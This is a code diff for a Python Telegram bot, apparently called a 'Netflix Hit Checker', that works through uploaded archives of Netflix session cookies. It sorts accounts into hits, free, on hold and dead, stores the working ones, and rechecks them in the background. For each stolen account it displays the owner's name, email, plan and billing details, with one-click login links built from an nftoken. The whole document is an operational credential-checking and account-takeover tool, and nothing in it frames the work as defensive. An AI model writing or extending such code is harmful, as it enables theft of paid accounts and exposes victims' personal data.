+        lines.append(f"⏳ <b>Expires:</b> <code>{_esc(nft.get('expires_at_utc') or 'N/A')}</code>")
+        btns.append([
+            {"text": "📱 Mobile", "url": f"https://www.netflix.com/unsupported?nftoken={tok}"},
+            {"text": "🖥️ PC", "url": f"https://www.netflix.com/login?nftoken={tok}"},
+            {"text": "📺 TV", "url": f"https://www.netflix.com/tv8?nftoken={tok}"},
+        ])
+    btns.append([
+        {"text": "⬅️ Back to Accounts", "callback_data": f"hits:{return_page}:{uuid.uuid4().hex[:4]}"},
+        {"text": "🏠 Home", "callback_data": f"home:{uuid.uuid4().hex[:4]}"},
+    ])
+    return "\n".join(lines), {"inline_keyboard": btns}
+
+def animate_check_to_inbox(token, chat_id, msg_id, local_path, fname):
+    tick = [0]
+    last_edit = [0.0]
+
+    def on_prog(done, total, cpm, counts, cur_file):
+        now = time.time()
+        if done < total and (now - last_edit[0]) < 1.8:
+            return
+        last_edit[0] = now
+        frame = SPINNER_FRAMES[tick[0] % len(SPINNER_FRAMES)]
+        tick[0] += 1
+        pct = int((done / total) * 100) if total else 0
+        bar = "▰" * int(12 * pct / 100) + "▱" * (12 - int(12 * pct / 100))
+        tg_edit(
+            token, chat_id, msg_id,
+            f"{frame} <b>Single-by-Single Random Checking</b>\n"
+            f"<code>[{bar}] {pct}%</code> ({done}/{total})\n"
+            f"⚡ <b>CPM:</b> <code>{cpm}</code> | 📄 <code>{_esc(cur_file)}</code>\n"
+            f"✅ Hits: <code>{counts['hits']}</code> | 🆓 Free: <code>{counts['free']}</code> | "
+            f"⏸️ Hold: <code>{counts['on_hold']}</code> | 💀 Dead: <code>{counts['dead']}</code>",
+        )
+
+    work_sub = os.path.join(WORK_DIR, f"tg_{uuid.uuid4().hex[:8]}")
+    try:
+        target = extract_archive_if_needed(local_path, work_sub)
+        res = run_random_single_check(target, progress_cb=on_prog)
+        tg_edit(
+            token, chat_id, msg_id,
+            f"🎉 <b>Check Complete!</b> (<code>{_esc(fname)}</code>)\n"
+            f"• Total: <code>{res['total']}</code> | ⚡ CPM: <code>{res['cpm']}</code>\n"
+            f"• ✅ Hits: <code>{res['hits']}</code> | 🆓 Free: <code>{res['free']}</code> | "
+            f"⏸️ Hold: <code>{res['on_hold']}</code> | 💀 Dead: <code>{res['dead']}</code>",
+            reply_markup={"inline_keyboard": [[{"text": "🎬 View Stored Accounts", "callback_data": f"hits:0:{uuid.uuid4().hex[:4]}"}]]},
+        )
+    finally:
+        _cleanup_path(local_path)
+        _cleanup_path(work_sub)
+
+def register_commands(token):
     tg_api(token, "setMyCommands", {
         "commands": [
-            {"command": "start", "description": "Welcome menu & status"},
-            {"command": "hits", "description": "Load cached active hits (10/page)"},
-            {"command": "sync", "description": "Sync hits from disk & trigger fetch"},
-            {"command": "clearcache", "description": "Clear cached hits (Admin)"},
+            {"command": "start", "description": "Welcome & mount status"},
+            {"command": "hits", "description": "Browse stored accounts (10/page)"},
+            {"command": "stats", "description": "Mount & bucket stats (Admin)"},
         ]
     })
 
-def build_welcome_message():
-    with BOT_CACHE_LOCK:
-        cached_count = len(BOT_CACHE)
-    return (
-        "<b>🎬 Netflix Hit Checker Bot</b>\n"
-        "━━━━━━━━━━━━━━━━━━\n"
-        f"• Group Chat ID: <code>{get_group_chat_id()}</code>\n"
-        f"• Cached Active Hits: <code>{cached_count}</code>\n"
-        f"• Last CPM: <code>{BACKGROUND_STATUS['last_cpm']}</code> | Threads: <code>{get_render_threads()}</code>\n"
-        f"• Background Fetch: <code>{html.escape(BACKGROUND_STATUS['last_fetch'])}</code>\n"
-        f"• Vault Summaries: <code>{BACKGROUND_STATUS['vault_uploads']}</code>\n"
-        "• Mode: <b>Random Single-by-Single (No cookie forwarding)</b>"
-    )
+def run_bot(token):
+    ensure_layout()
+    register_commands(token)
+    threading.Thread(target=mount_watcher_loop, args=(token,), daemon=True).start()
+    threading.Thread(target=background_hits_rechecker_loop, daemon=True).start()
 
-def build_welcome_keyboard():
-    return {
-        "inline_keyboard": [
-            [
-                {"text": "📦 Load Hits (10/page)", "callback_data": "menu:hits:0"},
-                {"text": "🔄 Sync & Fetch", "callback_data": "menu:sync"},
-            ],
-            [
-                {"text": "🗑️ Clear Cache", "callback_data": "menu:clear"},
-                {"text": "🏠 Refresh", "callback_data": "menu:home"},
-            ],
-        ]
-    }
-
-def build_hits_selector_keyboard(hit_ids, page=0, page_size=10):
-    total = len(hit_ids)
-    max_page = max(0, (total - 1) // page_size) if total else 0
-    page = max(0, min(page, max_page))
-    start = page * page_size
-    chunk = hit_ids[start:start + page_size]
-    rows = []
-    with BOT_CACHE_LOCK:
-        for idx, hid in enumerate(chunk, start=start + 1):
-            info = (BOT_CACHE.get(hid) or {}).get("info", {})
-            email = info.get("email") or "unknown"
-            country = info.get("countryOfSignup") or "??"
-            _, plan_label = derive_plan_info(info, True)
-            rows.append([{"text": f"{idx}. {country} | {plan_label} | {email[:20]}", "callback_data": f"hit:{hid}:{page}"}])
-    nav = []
-    if page > 0:
-        nav.append({"text": "⬅️ Previous", "callback_data": f"menu:hits:{page - 1}"})
-    if start + page_size < total:
-        nav.append({"text": "Next ➡️", "callback_data": f"menu:hits:{page + 1}"})
-    if nav:
-        rows.append(nav)
-    rows.append([{"text": "🏠 Home", "callback_data": "menu:home"}])
-    return {"inline_keyboard": rows}
-
-def build_hit_detail_view(item, return_page=0):
-    info = item.get("info", {})
-    _, plan_label = derive_plan_info(info, True)
-    lines = [
-        f"👤 Name: {_escape_html(info.get('accountOwnerName') or 'UNKNOWN')}",
-        f"📧 Email: {_escape_html(info.get('email') or 'UNKNOWN')}",
-        f"🌍 Country: {_escape_html(info.get('countryOfSignup') or 'UNKNOWN')}",
-        f"📦 Plan: {_escape_html(plan_label)}",
-        f"💰 Price: {_escape_html(info.get('planPrice') or 'N/A')}",
-        f"🗓️ Next Billing: {_escape_html(info.get('nextBillingDate') or 'UNKNOWN')}",
-        f"🎬 Quality: {_escape_html(info.get('videoQuality') or 'UNKNOWN')}",
-        f"📺 Streams: {_escape_html(info.get('maxStreams') or 'UNKNOWN')}",
-        f"⏸️ Hold Status: {_escape_html(info.get('holdStatus') or 'No')}",
-        f"🎭 Profiles: {_escape_html(info.get('profilesDisplay') or 'None')}",
-    ]
-    nft = item.get("nftoken") or {}
-    token = nft.get("token")
-    buttons = []
-    if token:
-        buttons.append([
-            {"text": "📱 Mobile Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
-            {"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"},
-        ])
-        buttons.append([{"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}])
-        nft_block = f"\n<b>🔑 NFToken:</b> <code>{_escape_html(token)}</code>\n<b>⏳ Valid Till:</b> <code>{_escape_html(nft.get('expires_at_utc') or 'N/A')}</code>"
-    else:
-        nft_block = "\n<b>🔑 NFToken:</b> <code>Unavailable</code>"
-    buttons.append([
-        {"text": "⬅️ Back to Hits", "callback_data": f"menu:hits:{return_page}"},
-        {"text": "🏠 Home", "callback_data": "menu:home"},
-    ])
-    return f"<b>✨ {_escape_html(plan_label.upper())} HIT DETAILS</b>\n━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines) + nft_block, {"inline_keyboard": buttons}
-
-def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id, num_threads=None):
-    threads_count = num_threads or get_render_threads()
-    last_edit = [0.0]
-
-    def on_prog(done, total, cpm, counts, fname):
-        now = time.time()
-        if done < total and (now - last_edit[0]) < 2.5:
-            return
-        last_edit[0] = now
-        pct = int((done / total) * 100) if total else 0
-        bar = "█" * int(14 * pct / 100) + "░" * (14 - int(14 * pct / 100))
-        tg_edit_message(
-            bot_token, chat_id, status_msg_id,
-            f"<b>⏳ Random Single Check...</b>\n<code>[{bar}] {pct}%</code> ({done}/{total}) | CPM: <code>{cpm}</code>\n"
-            f"✅ Hits: <code>{counts['hits']}</code> | ❌ Bad/Err: <code>{counts['bad'] + counts['errors']}</code>",
-        )
-
-    def on_hit(hit_record):
-        info = hit_record.get("info") or {}
-        _, plan_label = derive_plan_info(info, True)
-        tg_send_group(
-            bot_token,
-            f"🎯 <b>NEW HIT</b> | {html.escape(info.get('countryOfSignup') or '??')} | "
-            f"<b>{html.escape(plan_label)}</b> | <code>{html.escape(_mask_email(info.get('email')))}</code>",
-        )
-
-    result = run_cookie_check_single_by_single(cookie_source, num_threads=threads_count, progress_cb=on_prog, on_hit_cb=on_hit)
-    total = result["total"]
-    hits = result["hits"]
-    counts = result["counts"]
-    if total == 0:
-        tg_edit_message(bot_token, chat_id, status_msg_id, "❌ No valid Netflix cookies found in the uploaded file.")
-        return
-
-    summary = (
-        f"<b>✅ Check Complete</b>\n"
-        f"• Total: <code>{total}</code> | Active Hits: <code>{len(hits)}</code> | CPM: <code>{result.get('cpm', 0)}</code>\n"
-        f"• Skipped Free/Exp/Dup: <code>{counts['skipped_free']}/{counts['skipped_expired']}/{counts['skipped_dup']}</code>"
-    )
-    tg_send_group(bot_token, summary)
-    with BOT_CACHE_LOCK:
-        hit_ids = list(BOT_CACHE.keys())
-    if hit_ids:
-        total_pages = (len(hit_ids) - 1) // 10 + 1
-        tg_edit_message(
-            bot_token, chat_id, status_msg_id,
-            summary + f"\n\nShowing Page 1/{total_pages} (10/page):",
-            reply_markup=build_hits_selector_keyboard(hit_ids, 0, page_size=10),
-        )
-    else:
-        tg_edit_message(bot_token, chat_id, status_msg_id, summary, reply_markup=build_welcome_keyboard())
-
-def handle_document(token, message):
-    chat_id = message["chat"]["id"]
-    doc = message.get("document") or {}
-    file_name = doc.get("file_name") or "upload.txt"
-    file_id = doc.get("file_id")
-    lower = file_name.lower()
-    if not (lower.endswith(".txt") or lower.endswith(".zip")):
-        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "Please send a .txt or .zip file."})
-        return
-    info_res = tg_api(token, "getFile", {"file_id": file_id})
-    file_path = (info_res.get("result") or {}).get("file_path")
-    if not file_path:
-        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "❌ Failed to fetch file from Telegram."})
-        return
-    work_dir = os.path.join(WORK_DIR, uuid.uuid4().hex[:10])
-    safe_makedirs(work_dir)
-    local_file = os.path.join(work_dir, os.path.basename(file_name))
-    dl = requests.get(f"https://api.telegram.org/file/bot{token}/{file_path}", timeout=60)
-    local_file = safe_write_bytes(local_file, dl.content)
-    source_path = local_file
-    if lower.endswith(".zip"):
-        extract_dir = os.path.join(work_dir, "extracted")
-        safe_makedirs(extract_dir)
-        with zipfile.ZipFile(local_file, "r") as zf:
-            zf.extractall(extract_dir)
-        source_path = extract_dir
-    status_res = tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⏳ Preparing random single-by-single check...", "parse_mode": "HTML"})
-    status_msg_id = (status_res.get("result") or {}).get("message_id")
-    threads = get_render_threads()
-    threading.Thread(target=check_cookies_for_telegram, args=(source_path, token, chat_id, status_msg_id, threads), daemon=True).start()
-
-def handle_callback(token, cq):
-    cq_id = cq["id"]
-    user_id = (cq.get("from") or {}).get("id")
-    msg = cq.get("message") or {}
-    chat_id = (msg.get("chat") or {}).get("id")
-    msg_id = msg.get("message_id")
-    data = cq.get("data") or ""
-    tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id})
-
-    if data == "menu:home":
-        tg_edit_message(token, chat_id, msg_id, build_welcome_message(), reply_markup=build_welcome_keyboard())
-    elif data == "menu:sync":
-        added = sync_hits_from_results_dir()
-        FETCH_TRIGGER_EVENT.set()
-        with BOT_CACHE_LOCK:
-            total = len(BOT_CACHE)
-        tg_edit_message(token, chat_id, msg_id, f"🔄 Synced {added} disk hits (Total: {total}). Background fetch triggered.", reply_markup=build_welcome_keyboard())
-    elif data == "menu:clear":
-        if not is_admin(user_id):
-            tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only.", "show_alert": True})
-            return
-        clear_old_bot_cache()
-        tg_edit_message(token, chat_id, msg_id, "🗑️ Hit cache cleared.", reply_markup=build_welcome_keyboard())
-    elif data.startswith("menu:hits:"):
-        page = int(data.split(":")[-1] or 0)
-        with BOT_CACHE_LOCK:
-            hit_ids = list(BOT_CACHE.keys())
-        if not hit_ids:
-            sync_hits_from_results_dir()
-            with BOT_CACHE_LOCK:
-                hit_ids = list(BOT_CACHE.keys())
-        if not hit_ids:
-            tg_edit_message(token, chat_id, msg_id, "No active hits cached yet.", reply_markup=build_welcome_keyboard())
-            return
-        total_pages = (len(hit_ids) - 1) // 10 + 1
-        tg_edit_message(
-            token, chat_id, msg_id,
-            f"<b>📦 Active Hits ({len(hit_ids)}) — Page {page + 1}/{total_pages}</b>\nSelect an account:",
-            reply_markup=build_hits_selector_keyboard(hit_ids, page=page, page_size=10),
-        )
-    elif data.startswith("hit:"):
-        parts = data.split(":")
-        hid = parts[1] if len(parts) > 1 else ""
-        return_page = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
-        with BOT_CACHE_LOCK:
-            item = BOT_CACHE.get(hid)
-        if not item:
-            tg_edit_message(token, chat_id, msg_id, "Hit not found in cache.", reply_markup=build_welcome_keyboard())
-            return
-        text, kb = build_hit_detail_view(item, return_page=return_page)
-        tg_edit_message(token, chat_id, msg_id, text, reply_markup=kb)
-
-def run_telegram_bot(token):
-    create_base_folders()
-    load_bot_cache()
-    start_background_fetcher(token)
-    register_bot_commands(token)
     offset = 0
-    print(f"Bot running. Storage: {DATA_DIR} | Group: {get_group_chat_id()} | Threads: {get_render_threads()}")
+    print(f"Render Mount UI active at {MOUNT_PATH} | threads={get_threads()}")
     while True:
         res = tg_api(token, "getUpdates", {"offset": offset, "timeout": 30})
         if not res.get("ok"):
-            time.sleep(3)
+            time.sleep(2)
             continue
         for upd in res.get("result") or []:
             offset = upd["update_id"] + 1
             if "message" in upd:
                 msg = upd["message"]
-                text = (msg.get("text") or "").strip()
                 chat_id = msg["chat"]["id"]
+                frm = msg.get("from") or {}
+                uid = frm.get("id")
+                text = (msg.get("text") or "").strip()
+
                 if text.startswith("/start"):
-                    tg_api(token, "sendMessage", {
-                        "chat_id": chat_id,
-                        "text": build_welcome_message(),
-                        "parse_mode": "HTML",
-                        "reply_markup": build_welcome_keyboard(),
-                    })
-                elif text.startswith("/sync"):
-                    added = sync_hits_from_results_dir()
-                    FETCH_TRIGGER_EVENT.set()
-                    with BOT_CACHE_LOCK:
-                        total = len(BOT_CACHE)
-                    tg_api(token, "sendMessage", {
-                        "chat_id": chat_id,
-                        "text": f"🔄 Synced {added} hits from disk (Cached: {total}). Triggered background fetch.",
-                    })
-                elif text.startswith("/clearcache"):
-                    user_id = (msg.get("from") or {}).get("id")
-                    if not is_admin(user_id):
-                        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⛔ Admin only."})
-                        continue
-                    clear_old_bot_cache()
-                    tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "🗑️ Hit cache removed."})
+                    tg_send(token, chat_id, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
                 elif text.startswith("/hits"):
-                    with BOT_CACHE_LOCK:
-                        hit_ids = list(BOT_CACHE.keys())
-                    if not hit_ids:
-                        sync_hits_from_results_dir()
-                        with BOT_CACHE_LOCK:
-                            hit_ids = list(BOT_CACHE.keys())
-                    if not hit_ids:
-                        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "No active hits cached yet."})
+                    store = read_hits_store_fresh()
+                    ids = list(store.keys())
+                    if not ids:
+                        tg_send(token, chat_id, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
                     else:
-                        total_pages = (len(hit_ids) - 1) // 10 + 1
-                        tg_api(token, "sendMessage", {
-                            "chat_id": chat_id,
-                            "text": f"<b>📦 Active Hits ({len(hit_ids)}) — Page 1/{total_pages}</b>",
-                            "parse_mode": "HTML",
-                            "reply_markup": build_hits_selector_keyboard(hit_ids, 0, page_size=10),
-                        })
+                        pages = (len(ids) - 1) // 10 + 1
+                        tg_send(
+                            token, chat_id,
+                            f"🎬 <b>Stored Hits ({len(ids)}) — Page 1/{pages}</b>",
+                            reply_markup=build_hits_kb(ids, 0, 10),
+                        )
+                elif text.startswith("/stats"):
+                    if not is_admin(uid):
+                        tg_send(token, chat_id, "⛔ Admin only.")
+                        continue
+                    bc = RUNTIME_STATS["bucket_counts"]
+                    tg_send(
+                        token, chat_id,
+                        f"📊 <b>Mount Stats</b>\n"
+                        f"• Files Processed/Removed: <code>{RUNTIME_STATS['files_processed']}/{RUNTIME_STATS['files_removed']}</code>\n"
+                        f"• Hits Added/Rechecked/Removed: <code>{RUNTIME_STATS['hits_added']}/{RUNTIME_STATS['hits_rechecked']}/{RUNTIME_STATS['hits_removed']}</code>\n"
+                        f"• Buckets Free/Hold/Dead/Broken: <code>{bc['free']}/{bc['on_hold']}/{bc['dead']}/{bc['broken']}</code>",
+                    )
                 elif "document" in msg:
-                    handle_document(token, msg)
+                    doc = msg["document"]
+                    fname = doc.get("file_name") or "upload.txt"
+                    if not fname.lower().endswith((".txt", ".json", ".zip", ".rar")):
+                        tg_send(token, chat_id, "⚠️ Send .txt, .json, .zip, or .rar.")
+                        continue
+                    finfo = tg_api(token, "getFile", {"file_id": doc["file_id"]})
+                    fpath = (finfo.get("result") or {}).get("file_path")
+                    if not fpath:
+                        tg_send(token, chat_id, "❌ Download failed.")
+                        continue
+                    dl = requests.get(f"https://api.telegram.org/file/bot{token}/{fpath}", timeout=60)
+                    inbox_dest = os.path.join(INBOX_DIR, f"{uuid.uuid4().hex[:8]}_{os.path.basename(fname)}")
+                    atomic_write_bytes(inbox_dest, dl.content)
+                    m = tg_send(token, chat_id, f"{random.choice(SPINNER_FRAMES)} <b>Queued</b> <code>{_esc(fname)}</code>...")
+                    mid = (m.get("result") or {}).get("message_id")
+                    threading.Thread(target=animate_check_to_inbox, args=(token, chat_id, mid, inbox_dest, fname), daemon=True).start()
+
             elif "callback_query" in upd:
-                handle_callback(token, upd["callback_query"])
+                cq = upd["callback_query"]
+                cq_id = cq["id"]
+                frm = cq.get("from") or {}
+                uid = frm.get("id")
+                msg = cq.get("message") or {}
+                chat_id = (msg.get("chat") or {}).get("id")
+                mid = msg.get("message_id")
+                data = cq.get("data") or ""
+                tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "cache_time": 0})
+
+                if data.startswith("home:"):
+                    tg_edit(token, chat_id, mid, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
+                elif data.startswith("hits:"):
+                    parts = data.split(":")
+                    page = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 0
+                    store = read_hits_store_fresh()
+                    ids = list(store.keys())
+                    if not ids:
+                        tg_edit(token, chat_id, mid, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
+                        continue
+                    pages = (len(ids) - 1) // 10 + 1
+                    page = max(0, min(page, pages - 1))
+                    tg_edit(
+                        token, chat_id, mid,
+                        f"🎬 <b>Stored Hits ({len(ids)}) — Page {page + 1}/{pages}</b>",
+                        reply_markup=build_hits_kb(ids, page, 10),
+                    )
+                elif data.startswith("view:"):
+                    parts = data.split(":")
+                    hid = parts[1] if len(parts) > 1 else ""
+                    ret_page = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
+                    store = read_hits_store_fresh()
+                    rec = store.get(hid)
+                    if not rec:
+                        tg_edit(token, chat_id, mid, "⚠️ Account no longer in mount store.", reply_markup=build_welcome_kb(uid))
+                        continue
+                    txt, kb = build_account_card(rec, return_page=ret_page)
+                    tg_edit(token, chat_id, mid, txt, reply_markup=kb)
+                elif data.startswith("stats:"):
+                    if not is_admin(uid):
+                        tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only", "show_alert": True})
+                        continue
+                    bc = RUNTIME_STATS["bucket_counts"]
+                    tg_edit(
+                        token, chat_id, mid,
+                        f"📊 <b>Mount Stats</b>\n"
+                        f"• Processed/Removed: <code>{RUNTIME_STATS['files_processed']}/{RUNTIME_STATS['files_removed']}</code>\n"
+                        f"• Hits Added/Rechecked/Removed: <code>{RUNTIME_STATS['hits_added']}/{RUNTIME_STATS['hits_rechecked']}/{RUNTIME_STATS['hits_removed']}</code>\n"
+                        f"• Free/Hold/Dead/Broken: <code>{bc['free']}/{bc['on_hold']}/{bc['dead']}/{bc['broken']}</code>",
+                        reply_markup=build_welcome_kb(uid),
+                    )
+                elif data.startswith("clear:"):
+                    if not is_admin(uid):
+                        tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only", "show_alert": True})
+                        continue
+                    write_hits_store_fresh({})
+                    tg_edit(token, chat_id, mid, "🧹 Mount hits store cleared.", reply_markup=build_welcome_kb(uid))
 
 def main():
-    env_token = (os.environ.get("BOT_TOKEN") or "").strip()
-    if not env_token:
-        print("BOT_TOKEN environment variable is not set.")
+    token = (os.environ.get("BOT_TOKEN") or "").strip()
+    if not token:
+        print("BOT_TOKEN is required.")
         return
-    run_telegram_bot(env_token)
+    run_bot(token)
 
 if __name__ == "__main__":
     try:
         main()
     except KeyboardInterrupt:
-        print("\nStopped by user.")
+        print("\nStopped.")
